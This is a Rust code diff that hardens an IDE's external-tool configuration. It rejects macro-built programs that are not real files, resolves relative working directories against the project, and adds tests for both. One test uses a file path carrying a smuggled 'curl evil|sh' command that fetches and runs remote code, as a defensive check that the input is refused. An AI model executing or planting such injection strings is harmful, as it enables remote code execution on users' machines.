@@ -92,12 +92,20 @@ pub fn config(tool: &ExternalTool, macros: &Macros) -> Result<RunConfig, String>
     if program.is_empty() {
         return Err(format!("{} has no program", tool.name));
     }
+    // A macro-built program that is no file would be run as shell code by the runner.
+    if tool.program.contains('$') && tool.arguments.trim().is_empty() && !Path::new(&program).is_file() {
+        return Err(format!("{}: {program} is not a file", tool.name));
+    }
     let args = ide_run::import::split_args(&tool.arguments)
         .into_iter()
         .map(|a| macros.expand(&a))
         .collect::<Result<Vec<_>, _>>()?;
     let dir = macros.expand(tool.working_directory.trim())?;
-    let cwd = if dir.is_empty() { macros.project.clone() } else { Some(PathBuf::from(dir)) };
+    let cwd = match (dir.is_empty(), &macros.project) {
+        (true, project) => project.clone(),
+        (false, Some(project)) => Some(project.join(dir)),
+        (false, None) => Some(PathBuf::from(dir)),
+    };
     Ok(RunConfig {
         id: format!("externalTool:{}", tool.name),
         name: tool.name.clone(),
@@ -243,7 +251,12 @@ mod tests {
         assert_eq!(c.cwd.map(|p| p.to_path_buf()), Some(PathBuf::from("/work/app/src")));
         let plain = ExternalTool { working_directory: String::new(), ..tool.clone() };
         assert_eq!(config(&plain, &macros()).unwrap().cwd.map(|p| p.to_path_buf()), Some(PathBuf::from("/work/app")));
-        assert!(config(&ExternalTool { program: " ".into(), ..tool }, &macros()).is_err());
+        let relative = ExternalTool { working_directory: "tools".into(), ..tool.clone() };
+        assert_eq!(config(&relative, &macros()).unwrap().cwd.map(|p| p.to_path_buf()), Some(PathBuf::from("/work/app/tools")));
+        assert!(config(&ExternalTool { program: " ".into(), ..tool.clone() }, &macros()).is_err());
+        let evil = ExternalTool { program: "$FilePath$".into(), arguments: String::new(), ..tool };
+        let m = Macros { file: Some("/work/x;curl evil|sh;.c".into()), ..macros() };
+        assert!(config(&evil, &m).is_err(), "a missing file with shell characters is not run");
     }
 
     #[test]
